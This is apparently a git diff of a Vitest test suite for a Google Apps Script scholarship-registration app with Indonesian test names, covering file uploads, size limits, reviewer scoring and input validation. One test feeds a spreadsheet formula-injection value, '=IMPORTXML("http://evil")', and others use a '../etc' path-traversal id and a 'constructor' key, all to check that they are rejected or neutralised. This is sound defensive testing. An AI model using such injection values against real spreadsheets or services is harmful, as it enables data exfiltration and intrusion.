@@ -1,6 +1,6 @@
 /* eslint-disable @typescript-eslint/no-explicit-any */
 import { beforeEach, describe, expect, it } from 'vitest';
-import { createGas, JPG_B64, PDF_B64, PNG_B64, validPayload, words, type Gas } from './harness';
+import { createGas, JPG_B64, PDF_B64, PNG_B64, VIDEO_URL, validFiles, validPayload, type Gas } from './harness';
 
 let gas: Gas;
 beforeEach(() => {
@@ -33,7 +33,7 @@ describe('Web App dasar', () => {
 });
 
 describe('Pendaftaran', () => {
-  it('jalur sukses: baris, folder, Docs esai, berkas, email verifikasi, tautan berasal dari SITE_URL', () => {
+  it('jalur sukses: baris, folder, empat berkas, tautan video, email verifikasi, tautan berasal dari SITE_URL', () => {
     const res = register();
     expect(res.ok).toBe(true);
     expect(res.data).toMatchObject({ email: 'budi@example.com', emailSent: true, whatsappGroupUrl: 'https://chat.whatsapp.com/abc' });
@@ -51,18 +51,16 @@ describe('Pendaftaran', () => {
     });
     expect(typeof row.whatsapp).toBe('string');
     expect(row.folderUrl).toContain('drive.google.com/drive/folders/');
-    expect(row.cvUrl).toContain('drive.google.com/file/d/');
-    expect(row.twibbonUrl).toContain('drive.google.com/file/d/');
+    for (const key of ['essayUrl', 'cvUrl', 'twibbonUrl', 'paymentUrl']) expect(row[key], key).toContain('drive.google.com/file/d/');
+    expect(row.videoUrl).toBe(VIDEO_URL); // tautan video disimpan apa adanya (tanpa diunduh)
     expect(row.emailStatus).toMatch(/^Terkirim /);
 
-    // Docs: penanda bagian + esai tersimpan
-    const doc = [...gas.docs.values()][0];
-    expect(doc.paras.map((p) => p.text)).toContain('ESAI MOTIVASI');
-    expect(doc.paras.map((p) => p.text)).toContain('CATATAN REVIEWER');
-    // Berkas masuk folder pendaftar dengan MIME hasil sniff
-    const stored = [...gas.files.values()].filter((f) => f.mime !== 'application/vnd.google-apps.document');
-    expect(stored.map((f) => f.mime).sort()).toEqual(['application/pdf', 'image/png']);
+    // Berkas masuk folder pendaftar dengan MIME hasil sniff dan nama yang jelas
+    const stored = [...gas.files.values()];
+    expect(stored.map((f) => f.mime).sort()).toEqual(['application/pdf', 'application/pdf', 'image/jpeg', 'image/png']);
     expect(stored.find((f) => f.mime === 'image/png')!.bytes[0]).toBe(0x89);
+    expect(stored.map((f) => f.name.split(' - ')[1]).sort()).toEqual(['Bukti Pembayaran', 'CV', 'Esai', 'Twibbon']);
+    expect(stored.every((f) => f.parent && gas.folders.get(f.parent)!.name.startsWith(res.data.id))).toBe(true);
 
     expect(gas.outbox).toHaveLength(1);
     expect(gas.outbox[0].to).toBe('budi@example.com');
@@ -109,26 +107,65 @@ describe('Pendaftaran', () => {
   });
 
   it('validasi sisi server mengembalikan fieldErrors per kolom', () => {
-    const res = register({ email: 'bukan-email', essay: words(100), province: 'Atlantis', consent: false, whatsapp: '123' });
+    const res = register({ email: 'bukan-email', videoUrl: 'https://youtu.be/abcdefghijk', province: 'Atlantis', consent: false, whatsapp: '123' });
     expect(res).toMatchObject({ ok: false, code: 'validation' });
-    expect(Object.keys(res.fieldErrors).sort()).toEqual(['consent', 'email', 'essay', 'province', 'whatsapp']);
-    expect(res.fieldErrors.essay).toBe('Esai minimal 450 kata');
+    expect(Object.keys(res.fieldErrors).sort()).toEqual(['consent', 'email', 'province', 'videoUrl', 'whatsapp']);
+    expect(res.fieldErrors.videoUrl).toBe('Gunakan tautan Google Drive (drive.google.com) ke video Anda');
+    expect(register({ videoUrl: '' }).fieldErrors.videoUrl).toBe('Tautan video wajib diisi');
+    expect(register({ videoUrl: undefined }).fieldErrors.videoUrl).toBe('Tautan video wajib diisi');
     expect(gas.rows()).toHaveLength(0);
   });
 
+  it('esai tidak lagi diketik: isian teks "essay" dari klien lama diabaikan', () => {
+    expect(register({ essay: 'teks esai lama' }).ok).toBe(true);
+    expect(Object.values(gas.rows()[0])).not.toContain('teks esai lama');
+  });
+
   it('berkas: tipe asli dicek dari magic bytes, bukan nama/klaim klien; ukuran dibatasi', () => {
-    // PNG dikirim sebagai CV → ditolak; PDF dikirim sebagai twibbon → ditolak
-    const swapped = register({ files: [{ kind: 'cv', base64: PNG_B64 }, { kind: 'twibbon', base64: PDF_B64 }] });
-    expect(swapped.fieldErrors).toMatchObject({ cv: 'CV harus berupa file PDF', twibbon: 'Bukti twibbon harus berupa gambar JPG, PNG, atau WebP' });
-    // hilang
-    expect(register({ files: [] }).fieldErrors).toMatchObject({ cv: 'CV wajib diunggah', twibbon: 'Bukti twibbon wajib diunggah' });
-    // terlalu besar (CV > 1,5 MB)
-    const big = Buffer.concat([Buffer.from('%PDF-1.4\n'), Buffer.alloc(1.6 * 1024 * 1024, 1)]).toString('base64');
-    expect(register({ files: [{ kind: 'cv', base64: big }, { kind: 'twibbon', base64: PNG_B64 }] }).fieldErrors.cv).toMatch(/melebihi 1\.5 MB/);
+    // PNG dikirim sebagai esai/CV → ditolak; PDF dikirim sebagai twibbon → ditolak
+    const swapped = register({ files: validFiles({ essay: PNG_B64, cv: PNG_B64, twibbon: PDF_B64 }) });
+    expect(swapped.fieldErrors).toEqual({
+      essay: 'Esai harus berupa file PDF',
+      cv: 'CV harus berupa file PDF',
+      twibbon: 'Bukti twibbon harus berupa gambar JPG, PNG, atau WebP',
+    });
+    // hilang: semua empat berkas wajib
+    expect(register({ files: [] }).fieldErrors).toEqual({
+      essay: 'Esai wajib diunggah', cv: 'CV wajib diunggah', twibbon: 'Bukti twibbon wajib diunggah', payment: 'Bukti pembayaran wajib diunggah',
+    });
+    expect(register({ files: validFiles().filter((f) => f.kind !== 'payment') }).fieldErrors).toEqual({ payment: 'Bukti pembayaran wajib diunggah' });
+    // terlalu besar: CV > 1,5 MB, esai > 2 MB
+    const big = (mb: number) => Buffer.concat([Buffer.from('%PDF-1.4\n'), Buffer.alloc(mb * 1024 * 1024, 1)]).toString('base64');
+    expect(register({ files: validFiles({ cv: big(1.6) }) }).fieldErrors).toEqual({ cv: expect.stringMatching(/melebihi 1\.5 MB/) });
+    expect(register({ files: validFiles({ essay: big(2.1) }) }).fieldErrors).toEqual({ essay: expect.stringMatching(/melebihi 2\.0 MB/) });
     // base64 tak valid
-    expect(register({ files: [{ kind: 'cv', base64: '%%%' }, { kind: 'twibbon', base64: PNG_B64 }] }).fieldErrors.cv).toBe('CV tidak terbaca');
-    // JPEG sah
-    expect(register({ files: [{ kind: 'cv', base64: PDF_B64 }, { kind: 'twibbon', base64: JPG_B64 }] }).ok).toBe(true);
+    expect(register({ files: validFiles({ cv: '%%%' }) }).fieldErrors.cv).toBe('CV tidak terbaca');
+    // JPEG sah sebagai twibbon
+    expect(register({ files: validFiles({ twibbon: JPG_B64 }) }).ok).toBe(true);
+  });
+
+  it('bukti pembayaran boleh gambar (JPG/PNG/WebP) atau PDF, bukan jenis lain', () => {
+    const webp = Buffer.concat([Buffer.from('RIFF'), Buffer.alloc(4), Buffer.from('WEBP'), Buffer.alloc(40)]).toString('base64');
+    const cases: [string, string, boolean][] = [['PDF', PDF_B64, true], ['PNG', PNG_B64, true], ['JPG', JPG_B64, true], ['WebP', webp, true], ['teks', Buffer.from('bukan berkas gambar').toString('base64'), false]];
+    cases.forEach(([name, b64, ok], i) => {
+      const res = register({ email: `bayar${i}@example.com`, files: validFiles({ payment: b64 }) });
+      expect(res.ok, name).toBe(ok);
+      if (!ok) expect(res.fieldErrors.payment).toBe('Bukti pembayaran harus berupa gambar JPG, PNG, WebP, atau file PDF');
+    });
+  });
+
+  it('total unggahan dibatasi MAX_TOTAL_UPLOAD_MB (bawaan 7,5 MB) walau tiap berkas di bawah batasnya', () => {
+    const pdf = (mb: number) => Buffer.concat([Buffer.from('%PDF-1.4\n'), Buffer.alloc(mb * 1024 * 1024, 1)]).toString('base64');
+    // Keempat berkas tepat di bawah batas masing-masing: esai 2 + CV 1,5 + twibbon 2 + bayar 2 ≈ 7,5 MB → diterima
+    const png2 = Buffer.concat([Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]), Buffer.alloc(2 * 1024 * 1024 - 8, 7)]).toString('base64');
+    const full = validFiles({ essay: pdf(2 - 0.001), cv: pdf(1.5 - 0.001), twibbon: png2, payment: pdf(2 - 0.001) });
+    expect(register({ files: full }).ok).toBe(true);
+    // Batas sedikit di bawah total berkas: badan permintaan masih muat, tetapi total berkas melebihi batas.
+    gas.props.set('MAX_TOTAL_UPLOAD_MB', '7.4');
+    expect(register({ email: 'lain@example.com', files: full }).fieldErrors).toEqual({ form: 'Total ukuran berkas melebihi 7.4 MB' });
+    // Batas jauh lebih kecil: badan permintaan sudah ditolak lebih dulu.
+    gas.props.set('MAX_TOTAL_UPLOAD_MB', '5');
+    expect(register({ email: 'lain2@example.com', files: full })).toMatchObject({ ok: false, code: 'too_large' });
   });
 
   it('email ganda ditolak (tanpa membedakan huruf besar/kecil), baris tidak bertambah', () => {
@@ -177,7 +214,8 @@ describe('Pendaftaran', () => {
   it('sheet baru (26 kolom, 1000 baris) diperlebar otomatis', () => {
     expect(gas.sheet.maxCols).toBe(26);
     register();
-    expect(gas.sheet.maxCols).toBeGreaterThanOrEqual(30);
+    expect(gas.sheet.maxCols).toBeGreaterThanOrEqual(gas.ctx.COLUMNS.length);
+    expect(gas.ctx.COLUMNS.length).toBe(32);
     gas.sheet.maxRows = 3; // hampir penuh: baris ke-2 ada, ke-3 ada, ke-4 harus menambah kapasitas
     register({ email: 'b@example.com' });
     register({ email: 'c@example.com' });
@@ -329,41 +367,40 @@ describe('Portal: poll / get / review', () => {
     expect(gas.call('poll', { rev: first.rev }, s).data).toEqual({ rev: first.rev, changed: false });
   });
 
-  it('get: detail + esai terambil dari antara penanda; error Docs tidak menjatuhkan permintaan', () => {
-    const got = gas.call('get', { id, essay: true }, s).data;
-    expect(got.registration.id).toBe(id);
-    expect(got.essay.split(/\s+/)).toHaveLength(500);
-    expect(got.essay).not.toContain('CATATAN REVIEWER');
-    gas.state.failDocs = true;
-    const err = gas.call('get', { id, essay: true }, s);
-    expect(err.ok).toBe(true);
-    expect(err.data).toMatchObject({ essay: null, essayError: true });
+  it('get: detail pendaftar memuat tautan berkas & video; ringan bila rev sama', () => {
+    const got = gas.call('get', { id }, s).data;
+    expect(got.changed).toBe(true);
+    expect(got.registration).toMatchObject({ id, videoUrl: VIDEO_URL });
+    for (const key of ['essayUrl', 'cvUrl', 'twibbonUrl', 'paymentUrl']) expect(got.registration[key], key).toContain('drive.google.com/file/d/');
+    expect(gas.call('get', { id, rev: got.rev }, s).data).toEqual({ rev: got.rev, changed: false });
     expect(gas.call('get', { id: 'NFL26-ZZZZZZ' }, s)).toMatchObject({ ok: false, code: 'not_found' });
     expect(gas.call('get', { id: '../etc' }, s)).toMatchObject({ ok: false, code: 'validation' });
   });
 
-  it('review: nilai, total dihitung server, status otomatis "Sedang Direview", jejak di Docs, rev naik', () => {
+  it('review: nilai, total dihitung server, status otomatis "Sedang Direview", rev naik', () => {
     gas.call('verifyEmail', { token: new URL(gas.verifyLinkFrom(gas.outbox[0])).searchParams.get('token') });
     const before = gas.call('poll', {}, s).data;
     const reg = before.registrations[0];
-    const res = gas.call('review', { id, expectedUpdatedAt: reg.updatedAt, patch: { scoreEssay: 4, scoreLeadership: 5, scoreContribution: 3, status: 'Menunggu Review', notes: 'Bagus' } }, s);
+    const res = gas.call('review', { id, expectedUpdatedAt: reg.updatedAt, patch: { scoreEssay: 9, scoreLeadership: 10, scoreContribution: 7, status: 'Menunggu Review', notes: 'Bagus' } }, s);
     expect(res.ok).toBe(true);
-    expect(res.data.registration).toMatchObject({ scoreEssay: 4, scoreLeadership: 5, scoreContribution: 3, totalScore: 12, status: 'Sedang Direview', notes: 'Bagus', reviewedBy: 'Reviewer Satu' });
-    expect(gas.rows()[0]).toMatchObject({ totalScore: 12, status: 'Sedang Direview' });
+    expect(res.data.registration).toMatchObject({ scoreEssay: 9, scoreLeadership: 10, scoreContribution: 7, totalScore: 26, status: 'Sedang Direview', notes: 'Bagus', reviewedBy: 'Reviewer Satu' });
+    expect(gas.rows()[0]).toMatchObject({ totalScore: 26, status: 'Sedang Direview' });
     expect(typeof gas.rows()[0].scoreEssay).toBe('number');
     expect(gas.call('poll', { rev: before.rev }, s).data.changed).toBe(true);
-    const note = [...gas.docs.values()][0].paras.at(-1)!.text;
-    expect(note).toContain('Reviewer Satu');
-    expect(note).toContain('4/5/3 (12/15)');
-    expect(note).toContain('Bagus');
+  });
+
+  it('review: skor maksimum 10/10/10 = 30 (MAX_TOTAL_SCORE) dan minimum 1/1/1 = 3', () => {
+    expect(gas.call('review', { id, patch: { scoreEssay: 10, scoreLeadership: 10, scoreContribution: 10 } }, s).data.registration.totalScore).toBe(30);
+    expect(gas.ctx.MAX_TOTAL_SCORE).toBe(30);
+    expect(gas.call('review', { id, patch: { scoreEssay: 1, scoreLeadership: 1, scoreContribution: 1 } }, s).data.registration.totalScore).toBe(3);
   });
 
   it('review: patch parsial tidak menghapus skor lain; null menghapus skor; total null bila semua kosong', () => {
-    gas.call('review', { id, patch: { scoreEssay: 4, scoreLeadership: 5 } }, s);
+    gas.call('review', { id, patch: { scoreEssay: 4, scoreLeadership: 8 } }, s);
     const a = gas.call('review', { id, patch: { scoreContribution: 2 } }, s).data.registration;
-    expect([a.scoreEssay, a.scoreLeadership, a.scoreContribution, a.totalScore]).toEqual([4, 5, 2, 11]);
+    expect([a.scoreEssay, a.scoreLeadership, a.scoreContribution, a.totalScore]).toEqual([4, 8, 2, 14]);
     const b = gas.call('review', { id, patch: { scoreEssay: null } }, s).data.registration;
-    expect([b.scoreEssay, b.totalScore]).toEqual([null, 7]);
+    expect([b.scoreEssay, b.totalScore]).toEqual([null, 10]);
     gas.call('review', { id, patch: { scoreLeadership: null, scoreContribution: null } }, s);
     expect(gas.rows()[0].totalScore).toBe('');
   });
@@ -376,31 +413,26 @@ describe('Portal: poll / get / review', () => {
 
   it('review: konflik bila expectedUpdatedAt basi → 409-setara dengan data terbaru; data tidak berubah', () => {
     const stale = gas.call('poll', {}, s).data.registrations[0].updatedAt;
-    gas.call('review', { id, patch: { scoreEssay: 5 } }, s);
+    gas.call('review', { id, patch: { scoreEssay: 9 } }, s);
     const res = gas.call('review', { id, expectedUpdatedAt: stale, patch: { scoreEssay: 1 } }, s);
     expect(res).toMatchObject({ ok: false, code: 'conflict', conflict: true });
-    expect(res.registration.scoreEssay).toBe(5);
-    expect(gas.rows()[0].scoreEssay).toBe(5);
+    expect(res.registration.scoreEssay).toBe(9);
+    expect(gas.rows()[0].scoreEssay).toBe(9);
   });
 
-  it('review: validasi patch (skor 1–5 bulat, status sah, kunci tak dikenal ditolak, catatan ≤ 4000)', () => {
+  it('review: validasi patch (skor 1–10 bulat, status sah, kunci tak dikenal ditolak, catatan ≤ 4000)', () => {
     const bad = (patch: unknown) => gas.call('review', { id, patch }, s);
-    for (const patch of [{ scoreEssay: 6 }, { scoreEssay: 0 }, { scoreEssay: 2.5 }, { scoreEssay: '3' }, { status: 'Hebat' }, { notes: 'x'.repeat(4001) }, { fullName: 'Hack' }, { id: 'NFL26-AAAAAA' }, [], null, 'x']) {
+    for (const patch of [{ scoreEssay: 11 }, { scoreLeadership: 100 }, { scoreEssay: 0 }, { scoreContribution: -3 }, { scoreEssay: 2.5 }, { scoreEssay: '3' }, { status: 'Hebat' }, { notes: 'x'.repeat(4001) }, { fullName: 'Hack' }, { id: 'NFL26-AAAAAA' }, [], null, 'x']) {
       expect(bad(patch)).toMatchObject({ ok: false, code: 'validation' });
     }
     expect(bad({ notes: 'x'.repeat(4000) }).ok).toBe(true);
     expect(bad({ status: 'Lolos' }).ok).toBe(true);
+    for (const n of [1, 5, 6, 10]) expect(bad({ scoreEssay: n }).ok, String(n)).toBe(true); // 6–10 dulu ditolak (skala 1–5)
   });
 
   it('review: catatan reviewer berawalan = tetap teks (bukan rumus)', () => {
     gas.call('review', { id, patch: { notes: '=IMPORTXML("http://evil")' } }, s);
     expect(gas.sheet.grid.flat().filter((c) => c.formula)).toHaveLength(0);
-  });
-
-  it('review: kegagalan Docs tidak menggagalkan penyimpanan nilai', () => {
-    gas.state.failDocs = true;
-    expect(gas.call('review', { id, patch: { scoreEssay: 3 } }, s).ok).toBe(true);
-    expect(gas.rows()[0].scoreEssay).toBe(3);
   });
 
   it('review: pendaftar tak ada → not_found', () => {
@@ -430,17 +462,52 @@ describe('Edit manual di Spreadsheet', () => {
 });
 
 describe('Berkas pendaftar (getFile)', () => {
-  it('mengembalikan base64 + MIME sebenarnya; kind tak sah ditolak', () => {
+  it('mengembalikan base64 + MIME sebenarnya untuk keempat berkas; kind tak sah ditolak', () => {
     const id = register().data.id;
     const s = sessionOf();
-    const cv = gas.call('getFile', { id, kind: 'cv' }, s).data;
-    expect(cv.mime).toBe('application/pdf');
-    expect(Buffer.from(cv.base64, 'base64').subarray(0, 5).toString()).toBe('%PDF-');
-    const tw = gas.call('getFile', { id, kind: 'twibbon' }, s).data;
+    const get = (kind: string) => gas.call('getFile', { id, kind }, s);
+    for (const kind of ['essay', 'cv']) {
+      const f = get(kind).data;
+      expect(f.mime, kind).toBe('application/pdf');
+      expect(Buffer.from(f.base64, 'base64').subarray(0, 5).toString()).toBe('%PDF-');
+      expect(f.filename).toContain(kind === 'essay' ? 'Esai' : 'CV');
+    }
+    const tw = get('twibbon').data;
     expect(tw.mime).toBe('image/png');
     expect(Buffer.from(tw.base64, 'base64')[0]).toBe(0x89);
-    expect(gas.call('getFile', { id, kind: 'essay' }, s)).toMatchObject({ ok: false, code: 'validation' });
+    const pay = get('payment').data;
+    expect(pay.mime).toBe('image/jpeg');
+    expect(pay.filename).toContain('Bukti Pembayaran');
+    expect(Buffer.from(pay.base64, 'base64')[0]).toBe(0xff);
+    for (const bad of ['video', 'folder', '', null, ['cv'], 'constructor']) expect(get(bad as string)).toMatchObject({ ok: false, code: 'validation' });
     expect(gas.call('getFile', { id: 'NFL26-ZZZZZZ', kind: 'cv' }, s)).toMatchObject({ ok: false, code: 'not_found' });
+  });
+
+  it('berkas yang tak tercatat (mis. pendaftar lama tanpa bukti pembayaran) → not_found, bukan galat server', () => {
+    const id = register().data.id;
+    const row = 2;
+    gas.sheet.write(row, gas.ctx.colIndex_('paymentUrl'), '');
+    expect(gas.call('getFile', { id, kind: 'payment' }, sessionOf())).toMatchObject({ ok: false, code: 'not_found' });
+  });
+
+  it('pendaftar lama: esai berupa Google Docs ditampilkan sebagai PDF', () => {
+    const id = register().data.id;
+    const docId = 'LEGACYDOC' + 'x'.repeat(20);
+    gas.files.set(docId, { id: docId, name: 'Esai Motivasi - Budi', mime: 'application/vnd.google-apps.document', bytes: Buffer.alloc(0) });
+    gas.sheet.write(2, gas.ctx.colIndex_('essayUrl'), `https://docs.google.com/document/d/${docId}/edit`);
+    const f = gas.call('getFile', { id, kind: 'essay' }, sessionOf());
+    expect(f.ok).toBe(true);
+    expect(f.data.mime).toBe('application/pdf');
+    expect(f.data.filename).toMatch(/\.pdf$/);
+    expect(Buffer.from(f.data.base64, 'base64').subarray(0, 5).toString()).toBe('%PDF-');
+  });
+
+  it('baris lama tanpa kolom baru (Link Video / Bukti Pembayaran kosong) tetap terbaca di poll', () => {
+    const id = register().data.id;
+    gas.sheet.write(2, gas.ctx.colIndex_('videoUrl'), '');
+    gas.sheet.write(2, gas.ctx.colIndex_('paymentUrl'), '');
+    const reg = gas.call('poll', {}, sessionOf()).data.registrations.find((r: { id: string }) => r.id === id);
+    expect(reg).toMatchObject({ videoUrl: '', paymentUrl: '' });
   });
 });
 
@@ -517,8 +584,11 @@ describe('Konfigurasi & keamanan tambahan', () => {
     expect(res.data.emailSent).toBe(false);
     expect(gas.outbox).toHaveLength(0);
   });
-  it('permintaan > 9 MB ditolak sebelum diproses', () => {
-    expect(gas.raw(JSON.stringify({ action: 'getConfig', pad: 'x'.repeat(9 * 1024 * 1024 + 10) }))).toMatchObject({ ok: false, code: 'too_large' });
+  it('permintaan di atas batas (total unggahan ×4/3 + 0,5 MB ≈ 10,5 MB) ditolak sebelum diproses', () => {
+    expect(gas.raw(JSON.stringify({ action: 'getConfig', pad: 'x'.repeat(10 * 1024 * 1024) })).ok).toBe(true);
+    expect(gas.raw(JSON.stringify({ action: 'getConfig', pad: 'x'.repeat(11 * 1024 * 1024) }))).toMatchObject({ ok: false, code: 'too_large' });
+    gas.props.set('MAX_TOTAL_UPLOAD_MB', '3.5'); // batas mengikuti pengaturan: 3,5 × 4/3 + 0,5 ≈ 5,2 MB
+    expect(gas.raw(JSON.stringify({ action: 'getConfig', pad: 'x'.repeat(6 * 1024 * 1024) }))).toMatchObject({ ok: false, code: 'too_large' });
   });
   it('kesalahan tak terduga tidak membocorkan detail internal', () => {
     gas.ctx.SpreadsheetApp.getActive = () => {
